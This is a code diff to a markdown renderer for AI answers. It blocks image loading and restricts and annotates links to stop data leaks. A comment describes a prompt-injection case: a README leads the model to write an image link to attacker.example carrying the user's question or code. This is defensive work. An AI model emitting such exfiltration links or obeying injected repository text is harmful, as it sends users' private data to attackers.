@@ -42,7 +42,36 @@ function CodeBlock({ language, code }) {
   );
 }
 
+// Answers are model output, and the model reads repo text, which is untrusted.
+// An image loads by itself, so a README could get the model to write
+// ![](https://attacker.example/?q=<question or code>) and the browser would send
+// it. Images are therefore never loaded. Links still work, since following one
+// takes a click, but only for web and mail URLs, without a referrer, and with
+// the destination shown next to the link text.
+const SAFE_LINK = /^(https?:|mailto:)/i;
+
+function linkHost(href) {
+  try {
+    return new URL(href).host;
+  } catch {
+    return "";
+  }
+}
+
+function textOf(node) {
+  if (typeof node === "string" || typeof node === "number") return String(node);
+  if (Array.isArray(node)) return node.map(textOf).join("");
+  return node?.props ? textOf(node.props.children) : "";
+}
+
 const components = {
+  img({ alt }) {
+    return (
+      <span className="md-blocked-img" title="Images in answers aren't loaded, to keep your data private">
+        🖼 image not shown{alt ? `: ${alt}` : ""}
+      </span>
+    );
+  },
   pre({ children }) {
     const child = Array.isArray(children) ? children[0] : children;
     const className = child?.props?.className || "";
@@ -54,10 +83,16 @@ const components = {
     return <code className="md-inline-code">{children}</code>;
   },
   a({ children, href }) {
+    if (!href || !SAFE_LINK.test(href)) return <span>{children}</span>;
+    const host = linkHost(href);
+    const shown = host && !textOf(children).includes(host);
     return (
-      <a href={href} target="_blank" rel="noopener noreferrer">
-        {children}
-      </a>
+      <>
+        <a href={href} target="_blank" rel="noopener noreferrer nofollow" referrerPolicy="no-referrer">
+          {children}
+        </a>
+        {shown && <span className="md-link-host"> ({host})</span>}
+      </>
     );
   },
   table({ children }) {
